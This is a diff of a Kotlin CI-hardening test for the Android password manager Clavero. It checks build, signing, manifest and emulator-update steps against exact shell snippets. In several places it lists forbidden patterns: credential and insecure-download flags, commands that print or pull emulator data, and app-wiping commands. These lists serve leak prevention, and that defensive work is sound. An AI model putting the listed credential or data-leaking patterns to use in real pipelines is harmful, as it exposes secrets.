-     * 2.1.2, R-29 and R-30: play-bundle runs check-manifest.sh on the AAB it built, before uploading it, and build-firma (the
-     * steps it shares with build) refuses to sign a v* tag that is not newer than every other v* tag, before packaging.
+     * Task P.5 of 3.0 took the jobs of Google Play out (DP-7); check-manifest.sh still reads an AAB, in case they are ever made
+     * again. That a v* tag is looked at before anything is signed (2.1.2, R-30) is in the lines of puerta and firma, and in PuertaTest.
      */
-    private fun bundleAndTagOrder(y: String, script: String): List<String> {
+    private fun readsAnAab(script: String): List<String> {
         val problems = mutableListOf<String>()
-        val manifest = step(y, "play-bundle", "Check the bundle's merged manifest")
-        if (manifest == null || manifest.none { it.trim() == "run: bash scripts/check-manifest.sh --release app/build/outputs/bundle/release/app-release.aab" }) {
-            problems += "play-bundle without check-manifest on the AAB: $manifest"
-        } else {
-            val play = lines(y).filter { it.first == "play-bundle" }.map { it.second.trim() }
-            val at = play.indexOf("- name: Check the bundle's merged manifest")
-            val built = play.indexOf("- name: Build signed bundle")
-            val upload = play.indexOfFirst { it.startsWith("- uses: actions/upload-artifact@") }
-            if (built < 0 || at < built || upload < at) problems += "play-bundle order: built $built, manifest $at, upload $upload"
-        }
         if ("base/manifest/AndroidManifest.xml" !in script || "base/resources.pb" !in script) problems += "check-manifest.sh does not read an AAB"
-        val name = "Check that the tag is the newest version"
-        // Fix round 1 (I-1, m-1 to m-3): both signing jobs run the same script, scripts/check-tag-order.sh, before
-        // building or signing anything, on every v* tag.
-        for ((job, condition, before) in listOf(
-            Triple("build", "if: startsWith(github.ref, 'refs/tags/v') && github.job != 'build'", "Build the release APK"),
-            Triple("play-bundle", "if: startsWith(github.ref, 'refs/tags/v')", "Build signed bundle"),
-        )) {
-            val order = step(y, job, name)
-            if (order == null) {
-                problems += "$job without the tag order step"
-                continue
-            }
-            val ifs = order.filter { it.trimStart().startsWith("if:") }.map { it.trim() }
-            if (ifs != listOf(condition)) problems += "$job tag order if: $ifs"
-            val run = order.map { it.trim() }
-            if ("bash scripts/check-tag-order.sh" !in run) problems += "$job tag order does not run scripts/check-tag-order.sh: $run"
-            if ("git tag" in run.joinToString("\n")) problems += "$job tag order has its own copy of the logic"
-            val at = stepIndex(y, job, name)
-            val main = stepIndex(y, job, "Check that the commit is on main")
-            val sign = stepIndex(y, job, before)
-            if (main < 0 || at < main || sign < at) problems += "$job tag order position: main $main, order $at, sign $sign"
-        }
         return problems
     }
 
@@ -185,7 +591,7 @@ class WorkflowHardeningTest {
             // Final review, B2-1: the commit descends from the commit of every earlier vX.Y.Z, not only the newest one, so
             // a wrong tag left in the repository (its own run refused it) cannot be the only reference.
             "for t in \$earlier; do",
-            "git merge-base --is-ancestor \"\$t^{commit}\" \"\$sha\"",
+            "git merge-base --is-ancestor \"refs/tags/\$t^{commit}\" \"\$sha\"",
             "no desciende del de \$t: no se firma.",
             "exit 1",
         )) if (needed !in code) problems += "check-tag-order.sh without: $needed"
@@ -361,7 +767,7 @@ class WorkflowHardeningTest {
 
     /**
      * 3.0, part 1, closing task 1.6 (R-D, R8-21): the emulator job runs only by hand and off main, on the APKs of build
-     * (never build-firma's, signed with the upload key) and prueba-abort, read-only, with no environment, no secret, no
+     * (its copy signed with the public test key, never firma's) and prueba-abort, read-only, with no environment, no secret, no
      * step that hides a failure, nothing uploaded and no action but checkout and download-artifact. The same for the job of
      * the 16 KB image (R6-7), which needs only build's APK, and for the job of Google's image with Gboard, TalkBack and the
      * file picker (task S of 3.0) and the contract of the password field with a keyboard (task 0b.6), whose APK is
@@ -370,22 +776,30 @@ class WorkflowHardeningTest {
      */
     private fun emulator(y: String): List<String> =
         emulatorJob(
-            y, "emulador", "[build, prueba-abort]", listOf("Clavero-apk", "Clavero-prueba-abort"),
+            y, "emulador", "[build, prueba-abort]", listOf("Clavero-apk-prueba", "Clavero-prueba-abort"),
             listOf("alineacion.sh Clavero.apk", "arrancar.sh", "esperar.sh", "fa0-10.sh Clavero-prueba-abort.apk", "fa0-08.sh Clavero.apk"),
-        ) + emulatorJob(y, "emulador-16k", "[build]", listOf("Clavero-apk"), listOf("arrancar.sh 16k", "esperar.sh", "fa0-08.sh Clavero.apk")) +
+        ) + emulatorJob(y, "emulador-16k", "[build]", listOf("Clavero-apk-prueba"), listOf("arrancar.sh 16k", "esperar.sh", "fa0-08.sh Clavero.apk")) +
             emulatorJob(
-                y, "emulador-campo", "[build, prueba-campo]", listOf("Clavero-apk", "Clavero-prueba-campo"),
-                listOf("arrancar.sh google", "esperar.sh", "campo-contrato.sh Clavero-prueba-campo.apk", "campo-gboard.sh Clavero-prueba-campo.apk", "sonda-google.sh Clavero.apk"),
+                y, "emulador-campo", "[build, prueba-campo]", listOf("Clavero-apk-prueba", "Clavero-prueba-campo"),
+                listOf("arrancar.sh google", "esperar.sh", "campo-contrato.sh Clavero-prueba-campo.apk", "campo-pantalla.sh Clavero-prueba-campo.apk", "campo-gboard.sh Clavero-prueba-campo.apk", "campo-memoria.sh Clavero-prueba-campo.apk", "sonda-google.sh Clavero.apk"),
+            ) +
+            // Task P.1 (R6-8): the update from the published 2.1.2, checked and signed again before the emulator starts.
+            emulatorJob(
+                y, "emulador-subida", "[build]", listOf("Clavero-apk-prueba"),
+                listOf(
+                    "apk-2.1.2.sh \"\$RUNNER_TEMP/publicado\"", "arrancar.sh google", "esperar.sh",
+                    "subida.sh \"\$RUNNER_TEMP/publicado/publicado.apk\" \"\$RUNNER_TEMP/publicado/clavero-2.1.2.apk\" Clavero.apk",
+                ),
             ) + stepsThatGoOn(y)
 
     /**
      * Task 0b.7: in emulador-campo a red step does not hide what the next ones say, as one run costs an hour; the job is still
-     * red. Only those two steps, only once the emulator is ready, and no other condition.
+     * red. Only those four steps, only once the emulator is ready, and no other condition.
      */
     private fun stepsThatGoOn(y: String): List<String> {
         val code = lines(y).filter { it.first == "emulador-campo" }.map { it.second.trimEnd() }
         val found = code.withIndex().filter { it.value.startsWith("        if:") }.map { (i, line) -> line.trim() to code.drop(i).firstOrNull { "run:" in it }?.trim() }
-        val expected = listOf("campo-gboard.sh Clavero-prueba-campo.apk", "sonda-google.sh Clavero.apk")
+        val expected = listOf("campo-pantalla.sh Clavero-prueba-campo.apk", "campo-gboard.sh Clavero-prueba-campo.apk", "campo-memoria.sh Clavero-prueba-campo.apk", "sonda-google.sh Clavero.apk")
             .map { "if: ${'$'}{{ !cancelled() && steps.listo.outcome == 'success' }}" to "run: bash scripts/emulador/$it" }
         return if (found == expected) emptyList() else listOf("emulador-campo, conditions: $found")
     }
@@ -446,21 +860,52 @@ class WorkflowHardeningTest {
             "Check the core's .so in the APK" to """
                 run: |
                 rm -rf "@RUNNER_TEMP/so" && mkdir -p "@RUNNER_TEMP/so"
-                unzip -q -o app/build/outputs/apk/release/app-release.apk 'lib/*/libclavero_nucleo.so' -d "@RUNNER_TEMP/so"
+                unzip -q -o app/build/outputs/apk/release/app-release-unsigned.apk 'lib/*/libclavero_nucleo.so' -d "@RUNNER_TEMP/so"
                 abis="@(ls "@RUNNER_TEMP/so/lib" | sort | tr '\n' ' ')"
                 if [ "@abis" != "arm64-v8a armeabi-v7a x86_64 " ]; then
                 echo "::error::El APK lleva el núcleo para: @abis (tienen que ser arm64-v8a, armeabi-v7a y x86_64)."
                 exit 1
                 fi
                 for so in "@RUNNER_TEMP"/so/lib/*/libclavero_nucleo.so; do bash scripts/nucleo/comprobar-so.sh "@so"; done
-                contenido="@(unzip -l app/build/outputs/apk/release/app-release.apk)"
+                contenido="@(unzip -l app/build/outputs/apk/release/app-release-unsigned.apk)"
                 if ! grep -q ' lib/x86/' <<< "@contenido"; then
                 echo "::error::El APK ya no lleva lib/x86/: un móvil x86 de 32 bits no podrá instalarlo (Ruling de la tarea 0.6)."
                 exit 1
                 fi
             """,
             "No code of the test field in the APK" to """
-                run: bash scripts/comprobar-dex.sh app/build/outputs/apk/release/app-release.apk app/build/outputs/mapping/release/mapping.txt
+                run: bash scripts/comprobar-dex.sh app/build/outputs/apk/release/app-release-unsigned.apk app/build/outputs/mapping/release/mapping.txt
+            """,
+            // Task P.5: what is checked is the APK without a signature, the one that is published but for the signature.
+            "Build the release APK, unsigned" to """
+                run: ./gradlew :app:assembleRelease --no-daemon
+            """,
+            "Check the merged manifest" to """
+                run: bash scripts/check-manifest.sh --release app/build/outputs/apk/release/app-release-unsigned.apk
+            """,
+            "The unsigned APK and its SHA-256" to """
+                id: sin-firmar
+                run: |
+                cp app/build/outputs/apk/release/app-release-unsigned.apk Clavero-sin-firmar.apk
+                sha256sum Clavero-sin-firmar.apk | tee Clavero-sin-firmar.apk.sha256
+                suma="@(cut -d ' ' -f 1 Clavero-sin-firmar.apk.sha256)"
+                echo "sha256=@suma" >> "@GITHUB_OUTPUT"
+                {
+                echo "### APK sin firmar"
+                echo
+                echo "SHA-256 de \`Clavero-sin-firmar.apk\`: \`@suma\`"
+                } >> "@GITHUB_STEP_SUMMARY"
+            """,
+            "A copy signed with the public test key, for the emulators" to """
+                run: |
+                CLAVE_BASE64="@(base64 -w 0 app/debug.keystore)" CLAVE_ALMACEN=android CLAVE_ALIAS=androiddebugkey CLAVE_ENTRADA=android \
+                bash scripts/publicar/firmar.sh Clavero-sin-firmar.apk Clavero.apk
+                python3 -I scripts/publicar/comprobar-firma.py --sin-firmar Clavero-sin-firmar.apk --firmado Clavero.apk \
+                --huella C0014DF66F103A436485115FE0880512C9F05DB39E0E3A94D659997EE9411834
+                {
+                echo
+                echo "\`Clavero-apk-prueba\` lleva la **clave de prueba pública**: no distribuyas ese APK."
+                } >> "@GITHUB_STEP_SUMMARY"
             """,
         ),
         "prueba-campo" to mapOf(
@@ -477,8 +922,8 @@ class WorkflowHardeningTest {
                 run: |
                 set -o pipefail
                 apk=app/build/outputs/apk/pruebaCampo/app-pruebaCampo.apk
-                build_tools="@(ls -d "@ANDROID_HOME"/build-tools/*/ | sort -V | tail -n 1)"
-                badging="@("@{build_tools}aapt2" dump badging "@apk")"
+                build_tools="@ANDROID_HOME/build-tools/37.0.0"
+                badging="@("@build_tools/aapt2" dump badging "@apk")"
                 if ! grep -q "^package: name='io.github.egt17baa.seguridad.pruebacampo'" <<< "@badging"; then
                 echo "::error::La app de prueba no tiene el paquete io.github.egt17baa.seguridad.pruebacampo."
                 exit 1
@@ -496,7 +941,7 @@ class WorkflowHardeningTest {
                 echo "::error::comprobar-dex.sh no ha visto el código de prueba en la app de prueba: @salida"
                 exit 1
                 fi
-                certs="@("@{build_tools}apksigner" verify --print-certs "@apk")"
+                certs="@("@build_tools/apksigner" verify --print-certs "@apk")"
                 fp="@(grep -m 1 'certificate SHA-256 digest' <<< "@certs" | awk '{print toupper(@NF)}')"
                 if [ "@fp" != "C0014DF66F103A436485115FE0880512C9F05DB39E0E3A94D659997EE9411834" ]; then
                 echo "::error::La app de prueba no está firmada con la clave pública de depuración (@fp)."
@@ -548,7 +993,9 @@ class WorkflowHardeningTest {
             Triple("nucleo", accepted, accepted.replace("              exit 1\n", "")),
             Triple("nucleo", " prueba-campo:CLAVERO_FEATURE_PRUEBA_CAMPO; do", "; do"),
             Triple("build", "; do bash scripts/nucleo/comprobar-so.sh \"\$so\"; done", "; do :; done"),
-            Triple("build", "app-release.apk app/build/outputs/mapping/release/mapping.txt\n", "app-release.apk\n"),
+            Triple("build", "app-release-unsigned.apk app/build/outputs/mapping/release/mapping.txt\n", "app-release-unsigned.apk\n"),
+            Triple("build", "check-manifest.sh --release app/", "check-manifest.sh app/"),
+            Triple("build", ":app:assembleRelease --no-daemon", ":app:assembleRelease -PfirmaDePrueba=true --no-daemon"),
             Triple("prueba-campo", "scripts/comprobar-dex.sh \"\$apk\"", "true"),
             Triple("build", "      - name: Check the core's .so in the APK\n", "      - name: Check the core's .so in the APK\n        if: false\n"),
         )) assertTrue("$job: $from", fixedStepProblems(altered(job, from, to)).isNotEmpty())
@@ -563,7 +1010,7 @@ class WorkflowHardeningTest {
         val code = lines(y).filter { it.first == "prueba-campo" }.map { it.second.trimEnd() }
         if (code.isEmpty()) return listOf("no prueba-campo job")
         val problems = mutableListOf<String>()
-        for ((key, expected) in listOf("if" to "github.event_name == 'workflow_dispatch'", "needs" to "[nucleo]", "runs-on" to "ubuntu-latest")) {
+        for ((key, expected) in listOf("if" to offMain, "needs" to "[nucleo]", "runs-on" to "ubuntu-latest")) {
             val found = code.filter { it.startsWith("    $key:") }.map { it.trim() }
             if (found != listOf("$key: $expected")) problems += "$key: $found"
         }
@@ -575,7 +1022,8 @@ class WorkflowHardeningTest {
         val steps = code.filter { it.startsWith("      - ") }.map { it.trim().removePrefix("- ").substringBefore("@") }
         val expectedSteps = listOf(
             "uses: actions/checkout", "name: Check the Gradle wrapper (see the build job)", "uses: actions/setup-java",
-            "name: Install the Rust core's toolchain, cargo-ndk, the NDK and the Android 37 platform",
+            "name: Install the Rust core's toolchain and cargo-ndk", "name: Install the Android SDK and NDK, each with its SHA-256",
+            "name: Get the Gradle plugins (only a failed download is tried again)",
             "name: Test the bridge and the rules of the field", "name: Build the test app", "name: Check the test app", "uses: actions/upload-artifact",
         )
         if (steps != expectedSteps) problems += "steps: $steps"
@@ -601,7 +1049,7 @@ class WorkflowHardeningTest {
         assertEquals(emptyList<String>(), fieldVariantJob(yaml))
         val job = yaml.substring(yaml.indexOf("  prueba-campo:\n"))
         for ((from, to) in listOf(
-            "    if: github.event_name == 'workflow_dispatch'\n" to "",
+            "    if: $offMain\n" to "",
             "    needs: [nucleo]\n" to "    needs: [nucleo]\n    environment: firma\n",
             "scripts/check-manifest.sh --release" to "scripts/check-manifest.sh",
             "carries CLAVERO_FEATURE_PRUEBA_CAMPO" to "carries",
@@ -622,6 +1070,20 @@ class WorkflowHardeningTest {
         "senales_fatales() { cuenta \"las líneas del registro\" \"logcat -d -b main,crash > /data/local/tmp/registro && [ -s /data/local/tmp/registro ] && " +
             "grep -a -c 'Fatal signal .* pid \$1 ' /data/local/tmp/registro; rm -f /data/local/tmp/registro\"; }",
     )
+
+    /**
+     * Task P.2 (RB-4), exact: Android says which theme it has, or a command that changes nothing would pass; the app starts
+     * again with it, and its text is there.
+     */
+    private val bothThemes = """
+        for modo in no yes; do
+            adb_ shell cmd uimode night "@modo" > /dev/null
+            [ "@(adb_ shell cmd uimode night | tr -d '\r')" = "Night mode: @modo" ] || falla "Control: Android no cambia de tema (night @modo)."
+            adb_ shell am force-stop "@paquete"
+            abre
+            espera_texto "@no_carga" || falla "Control: la pantalla de fallo del núcleo no sale con el tema night @modo."
+        done
+    """.trimIndent().replace("@", "${'$'}")
 
     /**
      * What the emulator scripts must keep: no screenshots, the public key only, the controls first and the «after» as strict
@@ -675,7 +1137,7 @@ class WorkflowHardeningTest {
             "[ -z \"\$control_roto\" ] || falla", "[ -z \"\$faltan\" ] || falla",
         )
         // The plain ways of printing what the screen or a dumpsys says. It is no proof that nothing leaks: the review reads the rest.
-        for (name in listOf("sonda-google.sh", "campo.sh", "campo-contrato.sh", "campo-gboard.sh")) {
+        for (name in listOf("sonda-google.sh", "campo.sh", "campo-contrato.sh", "campo-gboard.sh", "campo-memoria.sh", "campo-pantalla.sh")) {
             for (bad in listOf("cat \"\$trabajo", "di \"\$(cat", "pull ")) if (bad in code.getValue(name)) problems += "$name uses $bad"
         }
         // Task 0b.6: its controls before any sequence, the 16 of them three times in the two fields, and any failure ends it in red.
@@ -686,10 +1148,11 @@ class WorkflowHardeningTest {
         needs(
             "campo.sh", "comprobar_apk \"\$1\"", "py autoprueba", "[ \"\${#orden_de_fallos[@]}\" -gt 0 ] || return 0", "\n    falla \"\$1: fallos distintos",
             // Only what the test app may answer reaches the log.
-            "sed -n 's/^Broadcast completed: result=-1, data=\"\\([0-9a-zñóíá -]*\\)\"$/\\1/p'",
+            "\n    autoprueba_de_dato\n", "\n    autoprueba_de_lo_comun\n", "[ -z \"\$(dato \"\$trabajo/teclado.txt\")\" ] || falla", "no recibía lo que se escribe hasta tocar otro campo",
         )
         val contrato = code.getValue("campo-contrato.sh")
         if (contrato.indexOf("Controles: bien.") !in 0 until contrato.indexOf("for vez in 1 2 3; do")) problems += "campo-contrato.sh runs without its controls first"
+        problems += updateScripts(code.getValue("apk-2.1.2.sh"), code.getValue("subida.sh"))
         // CI #183: a keyboard just installed is waited for, and Android's own setting says it is in use, not the exit code of `ime`.
         needs("comun.sh", "if [ \"\$(teclado_en_uso)\" = \"\$puesto\" ]; then return 0; fi", "[ \$((SECONDS - inicio)) -lt \"\$tope\" ] || break", "«ime» responde: ")
         needs("campo.sh", "pon_teclado \"\$paquete\" \"\$ESPERA_TECLADO\" || falla ")
@@ -704,14 +1167,175 @@ class WorkflowHardeningTest {
         val gboard = code.getValue("campo-gboard.sh")
         if (Regex("for vez in 1 2 3; do").findAll(gboard).count() != 2) problems += "campo-gboard.sh does not repeat the keys and Gboard three times"
         if (gboard.indexOf("\n    control_b4\n") !in 0 until gboard.indexOf("for vez in 1 2 3; do")) problems += "campo-gboard.sh runs without its control first"
+        // Task 0b.8: accessibility, focus, rotation and work, three times; what sees nothing says so by its control; and no crash on
+        // Android's own record, in the three scripts of the field.
+        needs(
+            "campo-pantalla.sh", "\ncomienza \"\$apk\"\n", "for vez in 1 2 3; do\n    b8_nodo\n    b9_dialogo_y_b8_eventos\n    vuelve\n    vacia_componiendo\n    giro\n",
+            "\ncon_talkback\n", "fallo \"B8, el control de los eventos\"", "[ \"\$malos\" -eq 0 ] || fallo", "[ \"\${BASH_REMATCH[2]}\" -le 16000 ] || fallo",
+            "espera_que accesibilidad apagada", "pm grant", "\ncuenta_fallos \"El campo no convive como se espera\"\n",
+        )
+        needs("campo.sh", "if [ \"\$todos\" -eq 0 ]; then fallo ", "elif [ \"\$malos\" -gt 0 ]; then fallo ", "py cierres ")
+        // CI #190: the one that listens to the events is ended by the name it gives itself, or no screen can be read for a minute.
+        needs("comun.sh", "'pkill -f \"^uiautomator\"'")
+        for ((name, s) in code) if (name != "comun.sh" && "pkill" in s) problems += "$name ends what it left running by itself"
+        // The review of task 0b.8: one field at a time (S-1), orders that arrive (S-2) and one that was on its way (S-4).
+        needs(
+            "campo-pantalla.sh", "\n    if oye \"Propio del diálogo\" borra; then\n", "\n        if oye \"De Android\"; then\n",
+            "llega ordena \$n || { fallo", "exige \"\$que, lo que viene de camino\" \"Propio\" bien= ",
+        )
+        // Task 0b.9 (B6): each measure in a new process, its two controls, and no dump kept nor printed.
+        needs(
+            "campo-memoria.sh", "\ncomienza \"\$apk\"\n", "for vez in 1 2 3; do\n    mide_memoria \"De hoy\" \"letra a letra\"\n    mide_memoria \"Propio\" \"letra a letra\"\n",
+            "\n    estrena\n", "|| falla \"La app de prueba no se cierra", "[ \"\$trozo\" -lt 8 ] || fallo", "[ \"\$veces\" -ge 1 ] || fallo \"B6, el control: ",
+            "else pide basura && ", "**El control de la basura no sale siempre", "\n    rm -f \"\$volcado\"\n    adb_ shell rm -f \"\$en_el_emulador\"", "\ncuenta_fallos \"B6 no se cumple\"\n",
+        )
+        val memoria = code.getValue("campo-memoria.sh")
+        for (bad in listOf("pantalla_dice", "hay_texto", "mira ", "exige ", "listo ")) {
+            if (bad in memoria) problems += "campo-memoria.sh asks for the text of the fields: $bad"
+        }
+        needs("emulador.py", "LETRAS[(i * 7 + 3) % len(LETRAS)]", "return pos == len(d) and etiqueta == 0x2C and objetos")
+        for (name in listOf("campo-contrato.sh", "campo-gboard.sh", "campo-memoria.sh", "campo-pantalla.sh")) needs(name, "\nmira_cierres\n")
         needs("alineacion.sh", "\"\$zipalign\" -c -P 16 4 \"\$apk\"", "falla \"Control: zipalign acepta", "py elf")
         val control = code.getValue("fa0-08.sh")
         if (control.indexOf("instala \"\$sin\"") !in 0 until control.indexOf("instala \"\$apk\"")) problems += "fa0-08.sh runs without its control first"
+        // Task P.2 (RB-4): still in the control, the screen without the core is seen with the light and the dark theme.
+        if (control.indexOf(bothThemes) !in control.indexOf("instala \"\$sin\"") until control.indexOf("detectores_ven ")) problems += "fa0-08.sh does not show the screen without the core with both themes"
         if (control.indexOf("detectores_ven ") !in control.indexOf("instala \"\$sin\"") until control.indexOf("instala \"\$apk\"")) problems += "fa0-08.sh trusts detectors that have not seen a report"
         val fa10 = code.getValue("fa0-10.sh")
         if (Regex("for n in 1 2 3; do").findAll(fa10).count() != 2) problems += "fa0-10.sh does not repeat the control and each mode three times"
         if (fa10.indexOf("\"\$control\"") !in 0 until fa10.indexOf("sin_informe ")) problems += "fa0-10.sh runs the guard without its control first"
         return problems
+    }
+
+    /**
+     * M-1 of the review of task P.1: the lines that make each check binding, whole, with the failure at their end, and the
+     * functions the rest trusts, whole too: with «falla» turned into «di», the text of the check would still be there.
+     */
+    private val bindingOfTheApk = """
+        curl -q --fail --silent --show-error --location --proto '=https' --proto-redir '=https' --retry 3 --max-time 300 -o "§publicado" "§URL" \
+        || falla "No se ha podido descargar el APK publicado de la 2.1.2."
+        suma_bien "§publicado" || falla "El APK descargado no tiene la suma SHA-256 de la 2.1.2 publicada."
+        certs="§("§(herramienta apksigner)" verify --print-certs "§1")" || falla "apksigner no da por buena la firma de §(basename "§1")."
+        [[ "§huella" =~ ^[0-9A-F]{64}§ ]] || falla "§(basename "§1") no tiene un solo firmante."
+        [ "§huella" = "§HUELLA_ANTIGUA_DE_SUBIDA" ] || falla "El APK publicado no está firmado con la clave de subida de entonces."
+        grep -q "^package: name='io.github.egt17baa.seguridad' versionCode='143' versionName='2.1.2' " <<< "§ficha" || falla "El APK publicado no es Clavero 2.1.2 con versionCode 143."
+        grep -Eq "^ *revision: \"§COMMIT\"\§" <<< "§control" || falla "El APK publicado no sale del commit de la v2.1.2."
+        [ "§huella" = "§HUELLA_DE_PRUEBA" ] || falla "La copia no está firmada con la clave pública de prueba."
+        iguales="§(sub entradas "§publicado" "§firmado")" || falla "La copia firmada de nuevo no tiene las entradas del APK publicado."
+        if suma_bien "§alterado"; then falla "Control: la suma acepta un APK con un byte cambiado."; fi
+        if [ "§salida" != 1 ] || [[ "§motivo" != "1 de "*" entradas son distintas" ]]; then falla "Control: las entradas no distinguen un APK con otro classes.dex."; fi
+    """.trimIndent().replace("§", "${'$'}").lines()
+
+    private val bindingOfTheUpdate = """
+        trap borra EXIT
+        comprobar_apk "§nuevo" "§paquete"
+        falla "§CASO, paso «§PASO»: §1.§NOTA §donde"
+        if [ "§modo" = cualquiera ] || [ "§DATO" = 1 ]; then return 0; fi; apagado=§((apagado + 1)) ;;
+        aqui_falla "en §ESPERA s no se ha visto §que (§buenas lecturas sin él, §malas fallidas)"
+        [ §((solas + a_mano)) = "§1" ] || aqui_falla "hay §solas copias automáticas de antes de la 3.0 y §a_mano a mano, y tenía que haber §1 en total"
+        sale="§(sub copia "§copia" "§antes" 2>&1)" || aqui_falla "§sale"
+        sale="§(sub instalado "§trabajo/ficha.txt" "§paquete" 2>&1)" || aqui_falla "§sale"
+        [ "§hay" = 0 ] || aqui_falla "siguen ahí §hay copias del caso anterior"
+        adb_ install -r "§nuevo" > "§trabajo/instala.txt" 2>&1 || aqui_falla "Android no actualiza la 2.1.2 (§(codigo_de_instalar))"
+        [ "§PRIMERA" = "§primera" ] || aqui_falla "la fecha de la primera instalación ha cambiado: no es una actualización"
+        [ "§VERSION" -gt "§version" ] || aqui_falla "el versionCode no sube (§version y §VERSION)"
+        [ "§codigo" = INSTALL_FAILED_UPDATE_INCOMPATIBLE ] || aqui_falla "Android no lo rechaza por la firma (§codigo)"
+    """.trimIndent().replace("§", "${'$'}").lines()
+
+    private val exactFunctions = mapOf(
+        "mira" to """
+            local sale r=0
+            pantalla || return 2
+            sale="§(sub "§1" "§trabajo/ui.xml" "§{@:2}" 2> /dev/null)" || r=§?
+            [ "§r" != 1 ] || return 1
+            [ "§r" = 0 ] && [[ "§sale" =~ ^([0-9]+)\ ([0-9]+)\ ([0-9]+)§ ]] || return 2
+            X="§{BASH_REMATCH[1]}" Y="§{BASH_REMATCH[2]}" DATO="§{BASH_REMATCH[3]}"
+        """,
+        "trae" to """
+            local alli aqui
+            alli="§(adb_ shell "sha256sum '§1'" 2> /dev/null | tr -d '\r')" || alli=""
+            adb_ exec-out "cat '§1'" > "§2" 2> /dev/null || aqui_falla "no se ha podido leer un archivo del emulador"
+            aqui="§(sha256sum < "§2")"
+            [[ "§{alli%% *}" =~ ^[0-9a-f]{64}§ ]] && [ "§{alli%% *}" = "§{aqui%% *}" ] || aqui_falla "un archivo del emulador no ha llegado entero"
+        """,
+    ).mapValues { (_, b) -> b.trimIndent().replace("§", "${'$'}").lines().joinToString("\n") { "    $it" } }
+
+    /**
+     * Task P.1 of 3.0 (R6-8): the 2.1.2 is the one published, checked before anything else reads it and downloaded with no
+     * credential, and every case goes from a clean install of it to `install -r` of the new one, with nothing in between that
+     * deletes the app or its data: a reinstall would make the whole test pass without any update.
+     */
+    private fun updateScripts(apk: String, update: String): List<String> {
+        val problems = mutableListOf<String>()
+        fun body(s: String, name: String) = s.substringAfter("\n$name() {\n", "").substringBefore("\n}\n")
+        val steps = listOf(
+            "releases/download/v2.1.2/Clavero-v2.1.2.apk", "3ab35808454d3525c44506e1070a241080b5774408be4bed333b33942fe3dd4c", "suma_bien \"\$publicado\"",
+            "HUELLA_ANTIGUA_DE_SUBIDA=\"$OLD_UPLOAD_CERT\"", "versionCode='143' versionName='2.1.2'", "9a994b07262e31f128fe89b81099019e16964451", "entradas \"\$publicado\" \"\$firmado\"",
+        )
+        for (s in steps) if (s !in apk) problems += "apk-2.1.2.sh without: $s"
+        if ("sha256sum --check --status" !in body(apk, "suma_bien")) problems += "apk-2.1.2.sh does not check the sum"
+        val order = listOf("suma_bien \"\$publicado\"", "certificado \"\$publicado\"", "aapt2)\" dump badging \"\$publicado\"", "version-control-info", " sign --ks ", "entradas \"\$publicado\"").map { apk.indexOf(it) }
+        if (order.any { it < 0 } || order != order.sorted()) problems += "apk-2.1.2.sh checks in another order: $order"
+        if (Regex("falla \"Control: ").findAll(apk).count() < 2) problems += "apk-2.1.2.sh without its two controls"
+        for (bad in listOf("Authorization", "TOKEN", "--user", "--netrc", "--insecure", " -k ", "gh api")) if (bad in apk) problems += "apk-2.1.2.sh uses $bad"
+
+        for ((name, script, binding) in listOf(Triple("apk-2.1.2.sh", apk, bindingOfTheApk), Triple("subida.sh", update, bindingOfTheUpdate))) {
+            val lines = script.lines().map { it.trim() }
+            for (b in binding) if (b !in lines && lines.none { it == "0) $b" || it == "1) $b" }) problems += "$name without the whole line: $b"
+            if (Regex("""\bexit\s+0\b|\bexit\s*(;|$)""", RegexOption.MULTILINE).containsMatchIn(script)) problems += "$name can end well before its end"
+            val twice = Regex("""(?m)^\s*(\w+)\(\) \{""").findAll(script).map { it.groupValues[1] }.groupingBy { it }.eachCount().filter { it.value > 1 }.keys
+            if (twice.isNotEmpty()) problems += "$name defines twice: $twice"
+        }
+        for ((name, b) in exactFunctions) if (body(update, name) != b) problems += "subida.sh: $name is not the reviewed one"
+        // I-1 and I-2: what the new version wrote is read by a new process, and the entry's content is looked at, not only its name.
+        fun inOrder(name: String, vararg steps: String) {
+            var from = 0
+            for (s in steps) {
+                val at = body(update, name).indexOf("\n    $s", from)
+                if (at < 0) problems += "subida.sh, $name without, in its order: $s" else from = at + 1
+            }
+        }
+        inOrder("segunda_entrada", "pulsa \"\$paquete\" \"Bloquear\"", "abre\n", "abre_con \"\$MAESTRA\"", "sleep 5", "espera_ver cualquiera nodo \"\$paquete\" \"\$UNA\"", "espera_ver cualquiera nodo \"\$paquete\" \"\$DOS\"", "copias_de_antes 1")
+        inOrder("caso_a", "crea_entrada \"\$crear_primera\" \"\$UNA\" \"\$TEXTO\"", "actualiza ", "mira_la_nota", "segunda_entrada", "mira_la_nota")
+        inOrder("caso_c", "pulsa \"\$paquete\" \"\$sin_copia\"", "abre\n", "abre_con \"\$MAESTRA\"", "sleep 5", "espera_ver cualquiera nodo \"\$paquete\" \"\$UNA\"", "copias_de_antes 0")
+        if ("nodo \"\$paquete\" \"\$TEXTO\"" !in body(update, "mira_la_nota")) problems += "subida.sh does not look at the note"
+
+        if (Regex("uninstall").findAll(update).count() != 1 || "adb_ uninstall" !in body(update, "desde_cero")) problems += "subida.sh deletes the app outside desde_cero"
+        for (bad in listOf("pm clear \"\$paquete\"", "pm uninstall", "    instala ", "/data/data/\$paquete/files -", "cat \"\$trabajo", "di \"\$(cat", " pull ")) if (bad in update) problems += "subida.sh uses $bad"
+        if ("adb_ install -r \"\$nuevo\"" !in body(update, "actualiza")) problems += "subida.sh does not update with install -r"
+        for (c in listOf("caso_a", "caso_b", "caso_c")) {
+            val b = body(update, c)
+            val at = listOf("desde_cero \"\$firmado\"", "copias_de_antes 0", "\n    actualiza ").map { b.indexOf(it) }
+            if (at.any { it < 0 } || at != at.sorted() || Regex("desde_cero").findAll(b).count() != 1) problems += "subida.sh, $c: $at"
+        }
+        for (c in listOf("caso_a", "caso_b")) for (s in listOf("lee_boveda", "copias_de_antes 1", "copia_igual", "rechaza_otra_maestra", "segunda_entrada")) if (s !in body(update, c)) problems += "subida.sh, $c without: $s"
+        if ("INSTALL_FAILED_UPDATE_INCOMPATIBLE" !in body(update, "control_de_la_firma") || "desde_cero \"\$publicado\"" !in body(update, "control_de_la_firma")) problems += "subida.sh without the control of the signature"
+        if ("\ncaso_a\ncaso_b\ncaso_c\ncontrol_de_la_firma\n" !in update) problems += "subida.sh does not run the three cases and the control"
+        // The invented master passwords are only typed, never said.
+        if (update.lines().any { l -> ("\$MAESTRA" in l || "\$OTRA_MAESTRA" in l) && listOf("di ", "falla ", "echo ").any { it in l } }) problems += "subida.sh says a password"
+        // The 2.1.2 would not make a vault with a weak one, and the update would fail after twenty minutes of CI.
